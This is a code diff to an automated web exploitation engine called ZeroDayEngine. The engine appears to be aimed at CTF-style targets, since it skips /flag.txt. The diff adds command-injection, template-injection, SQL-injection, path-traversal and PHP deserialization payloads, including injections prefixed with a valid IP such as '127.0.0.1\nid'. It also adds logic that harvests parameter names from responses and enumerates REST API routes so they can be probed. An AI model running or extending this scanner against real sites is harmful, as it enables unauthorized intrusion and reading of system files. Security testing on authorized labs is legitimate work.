@@ -181,21 +181,26 @@ class ZeroDayEngine:
 
         # Diagnostic payloads — each tests a specific behavior
         diagnostics = [
-            ('ARES_REFLECT_TEST', 'reflection'),       # Is input reflected?
-            ("'", 'single_quote'),                      # SQL special char
-            ('"', 'double_quote'),                      # Another SQL char
-            ('<script>', 'xss_angle'),                  # XSS/HTML injection
-            ('{{7*7}}', 'ssti_curly'),                  # Template injection
-            ('${7*7}', 'ssti_dollar'),                  # Alt template
-            ('../../../etc/passwd', 'lfi_traversal'),   # Path traversal
-            ('; id', 'cmdi_semicolon'),                 # Command separator
-            ('| id', 'cmdi_pipe'),                      # Command pipe
-            ('%0aid', 'cmdi_newline'),                   # Newline injection
-            ('$(id)', 'cmdi_subst'),                    # Command substitution
-            ('`id`', 'cmdi_backtick'),                  # Backtick subst
-            ("' OR '1'='1", 'sqli_or'),                 # SQL boolean
-            ('SLEEP(2)', 'sqli_sleep'),                 # SQL time-based
-            ('O:8:"stdClass":0:{}', 'deser_php'),       # PHP deserialization
+            ('ARES_REFLECT_TEST', 'reflection'),
+            ("'", 'single_quote'),
+            ('"', 'double_quote'),
+            ('<script>', 'xss_angle'),
+            ('{{7*7}}', 'ssti_curly'),
+            ('${7*7}', 'ssti_dollar'),
+            ('../../../etc/passwd', 'lfi_traversal'),
+            ('; id', 'cmdi_semicolon'),
+            ('| id', 'cmdi_pipe'),
+            ('%0aid', 'cmdi_newline'),
+            ('$(id)', 'cmdi_subst'),
+            ('`id`', 'cmdi_backtick'),
+            ("' OR '1'='1", 'sqli_or'),
+            ('SLEEP(2)', 'sqli_sleep'),
+            ('O:8:"stdClass":0:{}', 'deser_php'),
+            # CMDi with valid prefix (for ping/dns/health endpoints)
+            ('127.0.0.1\nid', 'cmdi_newline_prefixed'),
+            ('127.0.0.1%0aid', 'cmdi_newline_encoded'),
+            ('8.8.8.8$(id)', 'cmdi_subst_prefixed'),
+            ('uptime\nid', 'cmdi_chain_newline'),
         ]
 
         probes = []
@@ -203,16 +208,40 @@ class ZeroDayEngine:
             if ep_path in ('/', '/robots.txt', '/flag.txt'):
                 continue
 
-            # Get baseline response for this endpoint
+            # Get baseline response
             base_st, base_body, base_time = await self._fetch(ep_path)
             if base_st == 0:
                 continue
 
-            # Try each diagnostic on common params
-            params = ['cmd', 'q', 'search', 'id', 'file', 'name', 'input',
-                      'action', 'target', 'host', 'data', 'page', 'template']
+            # SMART PARAM EXTRACTION: read the response body for param hints
+            # Look for: param names in HTML forms, JSON keys, URL patterns, hints
+            body_text = ep_info.get('body', '') if isinstance(ep_info, dict) else str(ep_info)
+            discovered_params = set()
 
-            for param in params[:5]:
+            # Extract from HTML forms
+            for match in re.findall(r'name=["\']([a-zA-Z_]+)["\']', body_text):
+                discovered_params.add(match)
+            # Extract from JSON keys
+            for match in re.findall(r'"([a-zA-Z_]+)":', body_text):
+                if len(match) < 20:
+                    discovered_params.add(match)
+            # Extract from URL patterns in body
+            for match in re.findall(r'[?&]([a-zA-Z_]+)=', body_text):
+                discovered_params.add(match)
+            # Extract from hint text
+            for match in re.findall(r'(?:param|parameter|usage|try)[:\s]+[?&]?([a-zA-Z_]+)=', body_text, re.I):
+                discovered_params.add(match)
+
+            # Combine: discovered params FIRST (they're real), then generic fallbacks
+            generic_params = ['cmd', 'q', 'search', 'id', 'file', 'name', 'input',
+                              'action', 'target', 'host', 'data', 'page', 'template',
+                              'check', 'exec', 'command', 'c', 'domain', 'url']
+            params = list(discovered_params) + [p for p in generic_params if p not in discovered_params]
+
+            if discovered_params:
+                self._log(f'  Discovered params on {ep_path}: {list(discovered_params)[:8]}', '93')
+
+            for param in params[:8]:  # Try more params now that we prioritize discovered ones
                 for payload, probe_type in diagnostics:
                     enc = urllib.parse.quote(payload)
                     sep = '&' if '?' in ep_path else '?'
@@ -249,6 +278,58 @@ class ZeroDayEngine:
 
                 # Don't hammer the target
                 await asyncio.sleep(0.1)
+
+        # DEEP PROBE: For REST API endpoints, enumerate sub-routes
+        api_endpoints = [p for p in endpoints if '/rest:' in p or 'rest_route' in p]
+        for api_ep in api_endpoints:
+            # Re-fetch the FULL body (crawl truncates to 500 chars)
+            ns = api_ep.split(':')[-1] if ':' in api_ep else ''
+            if ns:
+                _, body_text, _ = await self._fetch(f'/index.php?rest_route=/{ns}')
+            else:
+                body_text = endpoints[api_ep].get('body', '') if isinstance(endpoints[api_ep], dict) else str(endpoints[api_ep])
+            # Extract route paths from the API response
+            # Match JSON keys like "/ares/v1/diagnostic" and href values
+            routes = re.findall(r'"(/[a-zA-Z0-9/_\-]+)"', body_text)
+            # Also try to parse as JSON and extract route keys
+            try:
+                api_data = json.loads(body_text)
+                if isinstance(api_data, dict) and 'routes' in api_data:
+                    routes.extend(api_data['routes'].keys())
+                if isinstance(api_data, dict) and 'namespaces' in api_data:
+                    for ns in api_data['namespaces']:
+                        routes.append(f'/{ns}')
+            except:
+                pass
+            routes = list(set(routes))
+            for route in routes:
+                if len(route) > 50 or route.count('/') > 5:
+                    continue
+                # Fetch each discovered route to find actual endpoints
+                route_url = f'/index.php?rest_route={route}'
+                st, body, tm = await self._fetch(route_url)
+                if st == 200 and len(body) > 10:
+                    # Extract params from this endpoint
+                    route_params = set()
+                    for match in re.findall(r'"([a-zA-Z_]{2,15})"', body):
+                        route_params.add(match)
+                    # Probe this endpoint with diagnostics
+                    for param in list(route_params)[:5]:
+                        for payload, probe_type in [('127.0.0.1\nid', 'cmdi_newline_prefixed'),
+                                                      ('uptime\nid', 'cmdi_chain'),
+                                                      ('$(id)', 'cmdi_subst'),
+                                                      ('{{7*7}}', 'ssti')]:
+                            enc = urllib.parse.quote(payload)
+                            test_url = f'{route_url}&{param}={enc}'
+                            pst, pbody, ptm = await self._fetch(test_url)
+                            probe = Probe(payload=payload, param=param, endpoint=route_url,
+                                          status=pst, body=pbody[:500], time_ms=ptm)
+                            probe.reflected = 'uid=' in pbody or '49' in pbody
+                            if probe.reflected:
+                                self._log(f'  🎯 DEEP PROBE HIT: {route}?{param}={probe_type}', '91')
+                                probes.append(probe)
+                            elif pst == 200 and len(pbody) > 20:
+                                probes.append(probe)
 
         self.probes = probes
         return probes
@@ -428,9 +509,15 @@ class ZeroDayEngine:
                 if payload.fitness > 0:
                     continue  # Already scored
 
-                # Test against the best predicted endpoint
+                # Test against predicted endpoints
+                # Also prepend valid data for command-context endpoints
                 for pred in predictions[:3]:
-                    enc = urllib.parse.quote(payload.dna)
+                    test_dna = payload.dna
+                    # If the param suggests a host/target context, prepend a valid IP
+                    if pred.param in ('target', 'host', 'ip', 'domain', 'check') and not test_dna.startswith(('127', '8.8', 'uptime', 'hostname')):
+                        test_dna = '127.0.0.1\n' + test_dna
+
+                    enc = urllib.parse.quote(test_dna)
                     sep = '&' if '?' in pred.endpoint else '?'
                     url = f'{pred.endpoint}{sep}{pred.param}={enc}'
                     st, body, time_ms = await self._fetch(url)
